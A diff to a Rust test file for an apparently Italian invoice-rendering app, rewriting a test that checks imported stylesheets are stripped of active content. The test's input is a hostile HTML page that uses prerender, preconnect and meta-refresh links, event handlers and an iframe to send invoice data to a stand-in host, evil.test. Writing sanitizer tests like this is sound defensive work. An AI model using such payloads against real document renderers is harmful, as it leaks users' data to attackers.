@@ -126,20 +126,35 @@ fn un_foglio_importato_e_la_sua_rimozione() {
     assert!(app.backend.render_invoice(&id, &ViewRef::Completa).is_ok());
 }
 
-/// The defence is the frame, which runs no script: the page is not filtered.
+/// The engine cleans it: what is left asks nothing of the network.
 #[test]
-fn un_foglio_ostile_passa_com_e_dopo_la_politica() {
-    let page = r#"<html><head><script>document.title='X'</script></head><body><img src="http://127.0.0.1:9/x"/></body></html>"#;
+fn un_foglio_ostile_perde_cio_che_agisce() {
+    let page = r#"<html><head><script>document.title='X'</script>
+        <link rel="prerender" href="http://evil.test/{//Denominazione}"/>
+        <link rel="preconnect" href="http://evil.test/"/>
+        <link rel="dns-prefetch" href="http://evil.test/"/>
+        <meta http-equiv="refresh" content="0;url=http://evil.test/"/></head>
+        <body onload="x()"><img src="http://evil.test/x"/><a href="http://evil.test/">qui</a>
+        <iframe srcdoc="&lt;link rel='preconnect' href='http://evil.test/'>"></iframe>
+        <h1>Fattura <xsl:value-of select="//Numero"/></h1></body></html>"#;
     let html = render_with(page).unwrap();
-    assert!(html.starts_with(POLICY), "{html}");
-    assert!(
-        html.contains("<script>document.title='X'</script>"),
-        "{html}"
-    );
-    assert!(
-        html.contains(r#"<img src="http://127.0.0.1:9/x">"#),
-        "{html}"
-    );
+    let rest = html.strip_prefix("<!DOCTYPE html>").unwrap();
+    let rest = rest.strip_prefix(POLICY).unwrap();
+    assert!(rest.contains("<h1>Fattura 42/A</h1>"), "{html}");
+    assert!(rest.contains("<a>qui</a>"), "{html}");
+    for gone in [
+        "evil.test",
+        "<script",
+        "<link",
+        "refresh",
+        "onload",
+        "<iframe",
+    ] {
+        assert!(!rest.contains(gone), "{gone}: {html}");
+    }
+
+    let error = render_with("<script>x()</script>").unwrap_err();
+    assert_eq!(error.code, "trasformazione");
 }
 
 /// Before it, the meta element would put the page in quirks mode.
